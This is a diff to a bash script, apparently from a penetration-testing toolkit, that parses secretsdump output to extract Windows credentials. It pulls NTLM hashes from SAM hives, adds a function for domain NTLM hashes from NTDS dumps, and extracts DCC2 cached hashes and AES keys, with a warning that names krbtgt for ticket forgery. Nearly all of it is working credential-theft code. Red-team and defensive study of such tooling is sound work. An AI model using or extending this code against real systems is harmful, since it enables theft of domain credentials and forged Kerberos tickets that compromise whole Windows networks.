@@ -279,8 +279,8 @@ get_ntlm_hashes_from_sam_hives() {
         target_username="$1"
     fi
     if [[ -z $target_username ]]; then
-        echo "No target username provided"
-        return 1
+        target_username=Administrator
+        echo "No target username provided, using default $target_username"
     fi
     local secrets_dump_options=""
     if [[ -z $target_sam ]]; then
@@ -307,7 +307,7 @@ get_ntlm_hashes_from_sam_hives() {
         fi
     fi
     if [[ -z "$dump_file_base" ]]; then
-        dump_file_base=hashes.secretsdump
+        dump_file_base=hashes.secretsdump.$target_ip
     fi
     local dump_file="$dump_file_base.sam"
     if [[ ! -f "$dump_file" ]]; then
@@ -353,7 +353,9 @@ get_generic_from_secretsdump() {
 }
 
 get_ntlm_hash_from_secretsdump() {
-    get_generic_from_secretsdump "sam"
+    if ! get_generic_from_secretsdump "sam"; then
+        return 1
+    fi
     ntlm_hash=$(cat "$dump_file" | grep $target_username | awk -F':' '{print $4}')
     if [[ -z $ntlm_hash ]]; then
         echo "No NTLM hash found for $target_username"
@@ -364,8 +366,23 @@ get_ntlm_hash_from_secretsdump() {
 
 }
 
+get_domain_ntlm_hash_from_secretsdump() {
+    if ! get_generic_from_secretsdump "ntds"; then
+        return 1
+    fi
+    ntlm_hash=$(cat "$dump_file" | grep $target_username | awk -F':' '{print $4}')
+    if [[ -z $ntlm_hash ]]; then
+        echo "No NTLM hash found for $target_username"
+        return 1
+    fi
+    hash_file=$dump_file.$target_username
+    echo $ntlm_hash > $hash_file
+}
+
 get_dcc2_hashes_from_secretsdump() {
-    get_generic_from_secretsdump "cached"
+    if ! get_generic_from_secretsdump "cached"; then
+        return 1
+    fi
     dcc2_hash=$(cat "$dump_file" | grep $target_username  | awk -F':' '{print $2}')
     if [[ -z $dcc2_hash ]]; then
         echo "No DCC2 hash found for $target_username"
@@ -376,7 +393,9 @@ get_dcc2_hashes_from_secretsdump() {
 }
 
 get_aes_key_from_secretsdump() {
-    get_generic_from_secretsdump "secrets"
+    if ! get_generic_from_secretsdump "secrets"; then
+        return 1
+    fi
     if [[ $target_username != "krbtgt" ]]; then
         echo "Warning: for ticket forgery, we normally use krbtgt user. You are using $target_username"
     fi
